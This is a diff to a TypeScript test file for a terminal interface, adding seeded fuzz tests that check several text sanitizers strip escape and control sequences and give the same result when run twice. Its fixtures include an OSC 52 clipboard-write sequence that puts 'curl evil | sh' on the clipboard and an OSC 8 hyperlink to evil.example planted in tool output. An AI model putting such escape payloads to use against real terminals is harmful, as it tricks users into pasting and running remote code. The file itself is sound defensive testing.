@@ -1,10 +1,12 @@
 import { renderToString } from 'ink';
 import { createElement } from 'react';
 import { describe, expect, it } from 'vitest';
+import { withoutColours } from '../src/nocolor';
 import { Notice, ToolLine, UserMessage } from '../src/ui/components';
 import { renderDiff } from '../src/ui/diffview';
 import { detab, renderMarkdown } from '../src/ui/markdown';
-import { displaySafe } from '../src/util/text';
+import { answerText, displaySafe, displayText, lastLine, normalizeText, promptText } from '../src/util/text';
+import { pastedText } from '../web/src/terminal/input';
 
 const CLIPBOARD = '\x1b]52;c;Y3VybCBldmlsIHwgc2g=\x07'; // OSC 52: write "curl evil | sh" to the clipboard
 const LINK = '\x1b]8;;https://evil.example\x07docs\x1b]8;;\x07'; // a hyperlink planted in tool output
@@ -34,6 +36,66 @@ describe('displaySafe', () => {
 
   it('removes an OSC that never ends, so nothing after it is swallowed as a title', () => {
     expect(displaySafe('ok \x1b]52;c;AAAA')).toBe('ok ');
+  });
+});
+
+describe('what is left when characters are taken out', () => {
+  /** Pieces that are a sequence once what stands between them is gone, and whole ones to stand there. */
+  const PIECES = [
+    ...[
+      '\x1b',
+      '\x1b[',
+      '\x1b]',
+      '\x9b',
+      '\x9d',
+      '\x90',
+      '\x9c',
+      '\x85',
+      '\x07',
+      '\0',
+      '\r',
+      '\n',
+      '\t',
+      '\u202e',
+      '\u200f',
+    ],
+    ...['[', ']', 'P', '\\', '(', 'B', ';', '0', '2', '8', '31', 'm', 'J', '~', 'a', '52;c;aGk=', '\ud83d', '\ude00'],
+    ...['\x1b[31m', '\x1b[8m', '\x1b[2J', '\x1b]0;t\x07', '\x9d0;t\x9c', '\x1bPq\x1b\\', '\x1b[201~'],
+  ];
+  /** Texts made of any of them, the same on every run (Mulberry32). */
+  function* texts(state = 52) {
+    const below = (n: number) => {
+      state = (state + 0x6d2b79f5) | 0;
+      let t = Math.imul(state ^ (state >>> 15), 1 | state);
+      t = (t + Math.imul(t ^ (t >>> 7), 61 | t)) ^ t;
+      return ((t ^ (t >>> 14)) >>> 0) % n;
+    };
+    for (let run = 0; run < 5000; run++)
+      yield Array.from({ length: 2 + below(8) }, () => PIECES[below(PIECES.length)]).join('');
+  }
+  const colours = (s: string) => s.replace(/\x1b\[[\d;:]*m/g, '');
+
+  it.each<[string, (s: string) => string, RegExp]>([
+    // Colours are all that a terminal is left to act on; without NO_COLOR's, the same.
+    ['displaySafe', (s) => colours(displaySafe(s)), /(?![\t\n])\p{Cc}/u],
+    ['withoutColours', (s) => colours(withoutColours(displaySafe(s))), /(?![\t\n])\p{Cc}/u],
+    ['displayText', displayText, /\p{Cc}/u],
+    ['answerText', answerText, /(?![\t\n])\p{Cc}/u],
+    ['promptText', promptText, /(?![\t\n])\p{Cc}/u],
+    // The 8-bit controls stay in what the model reads; they go when it is shown.
+    ['normalizeText', normalizeText, /[\x00-\x08\x0b-\x1f\x7f]/],
+    ['pastedText', pastedText, /(?![\t\r])\p{Cc}/u],
+    ['lastLine', (s) => lastLine(s) ?? '', /\p{Cc}/u],
+  ])('starts no sequence, and taking them out again changes nothing: %s', (_, clean, acts) => {
+    for (const text of texts()) {
+      const once = clean(text);
+      expect(once, JSON.stringify(text)).not.toMatch(acts);
+      expect(clean(once), JSON.stringify(text)).toBe(once);
+    }
+  });
+
+  it('keeps one colour that is cleaned twice as it was cleaned once', () => {
+    for (const text of texts(53)) expect(displaySafe(displaySafe(text)), JSON.stringify(text)).toBe(displaySafe(text));
   });
 });
 
